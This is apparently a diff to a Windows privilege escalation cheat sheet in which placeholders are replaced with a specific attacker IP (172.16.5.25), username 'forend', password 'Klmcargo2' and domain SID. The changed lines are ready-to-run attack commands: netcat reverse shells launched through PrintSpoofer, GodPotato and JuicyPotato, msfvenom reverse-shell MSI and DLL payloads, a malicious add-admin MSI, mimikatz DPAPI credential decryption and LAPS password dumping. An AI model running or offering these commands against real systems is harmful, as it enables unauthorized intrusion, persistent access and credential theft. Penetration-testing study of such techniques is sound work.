@@ -43,14 +43,14 @@ Windows Privilege Escalation
 > 
 > # PrintSpoofer applicability depends on Windows build, token privileges, and service context.
 > PrintSpoofer.exe -i -c cmd
-> PrintSpoofer.exe -c "nc.exe <IP> 4444 -e cmd"
+> PrintSpoofer.exe -c "nc.exe 172.16.5.25 4444 -e cmd"
 > 
 > # GodPotato compatibility varies by build/runtime and execution context; do not assume universal support.
 > GodPotato.exe -cmd "cmd /c whoami"
-> GodPotato.exe -cmd "nc.exe <IP> 4444 -e cmd.exe"
+> GodPotato.exe -cmd "nc.exe 172.16.5.25 4444 -e cmd.exe"
 > 
 > # JuicyPotato is a legacy technique with CLSID, COM-launch, architecture, and OS/build prerequisites.
-> JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -a "/c nc.exe <IP> 4444 -e cmd.exe" -t *
+> JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -a "/c nc.exe 172.16.5.25 4444 -e cmd.exe" -t *
 > ```
 
 ### Service Misconfigurations
@@ -73,7 +73,7 @@ Windows Privilege Escalation
 > 
 > # Weak service permissions (change service binary path)
 > accesschk.exe -uwcqv "Authenticated Users" * /accepteula
-> accesschk.exe -uwcqv "<username>" * /accepteula
+> accesschk.exe -uwcqv "forend" * /accepteula
 > # SERVICE_CHANGE_CONFIG may permit changes; verify permissions and service identity first.
 > # CMD syntax; disruptive to the service. Use only in a lab and restore the original binPath.
 > sc.exe qc <service>
@@ -100,7 +100,7 @@ Windows Privilege Escalation
 > reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s
 > 
 > # PowerShell history
-> type C:\Users\<user>\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+> type C:\Users\forend\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 > Get-Content (Get-PSReadLineOption).HistorySavePath
 > 
 > # Search files for passwords
@@ -185,7 +185,7 @@ Windows Privilege Escalation
 > Get-ItemProperty HKCU:\Software\Policies\Microsoft\Windows\Installer
 > 
 > # If both = 1, generate malicious MSI payload
-> msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f msi -o privesc.msi
+> msfvenom -p windows/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f msi -o privesc.msi
 > # OR add a local admin user:
 > msfvenom -p windows/adduser USER=hacker PASS=Hacker123! -f msi -o adduser.msi
 > 
@@ -215,7 +215,7 @@ Windows Privilege Escalation
 > icacls "C:\Path\To\CandidateDirectory"
 > 
 > # Step 4: Generate malicious DLL
-> msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f dll -o <missing_dll_name>.dll
+> msfvenom -p windows/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f dll -o <missing_dll_name>.dll
 > 
 > # Step 5: Place DLL in writable directory and restart service
 > sc stop <service> && sc start <service>
@@ -233,16 +233,16 @@ Windows Privilege Escalation
 > # credential type, and sometimes domain backup keys. A password or SYSTEM access alone does not guarantee decryption.
 > 
 > # Find DPAPI credential files
-> dir C:\Users\<user>\AppData\Local\Microsoft\Credentials\ /a
-> dir C:\Users\<user>\AppData\Roaming\Microsoft\Credentials\ /a
+> dir C:\Users\forend\AppData\Local\Microsoft\Credentials\ /a
+> dir C:\Users\forend\AppData\Roaming\Microsoft\Credentials\ /a
 > 
 > # Find DPAPI Master Keys
-> dir C:\Users\<user>\AppData\Roaming\Microsoft\Protect\ /a /s
+> dir C:\Users\forend\AppData\Roaming\Microsoft\Protect\ /a /s
 > 
 > # Decrypt with mimikatz (if SYSTEM or user session)
 > mimikatz# sekurlsa::dpapi
-> mimikatz# dpapi::cred /in:C:\Users\<user>\AppData\Local\Microsoft\Credentials\<file>
-> mimikatz# dpapi::masterkey /in:C:\Users\<user>\AppData\Roaming\Microsoft\Protect\<SID>\<file> /password:<pass>
+> mimikatz# dpapi::cred /in:C:\Users\forend\AppData\Local\Microsoft\Credentials\<file>
+> mimikatz# dpapi::masterkey /in:C:\Users\forend\AppData\Roaming\Microsoft\Protect\S-1-5-21-3842939050-3880317879-2865463114\<file> /password:Klmcargo2
 > 
 > # SharpDPAPI – .NET DPAPI extraction
 > .\SharpDPAPI.exe credentials             # Extract all credentials
@@ -269,8 +269,8 @@ Windows Privilege Escalation
 > # For Windows LAPS, inspect configured msLAPS-* attributes and their ACLs.
 > 
 > # From Linux (netexec)
-> netexec ldap <DC-IP> -u <user> -p <pass> -M laps
-> netexec smb <IP> -u <user> -p <pass> -M laps
+> netexec ldap 172.16.5.5 -u forend -p Klmcargo2 -M laps
+> netexec smb 172.16.5.25 -u forend -p Klmcargo2 -M laps
 > 
 > # pyLAPS CLI options vary by project/version; run the installed tool with --help and verify syntax.
 > 
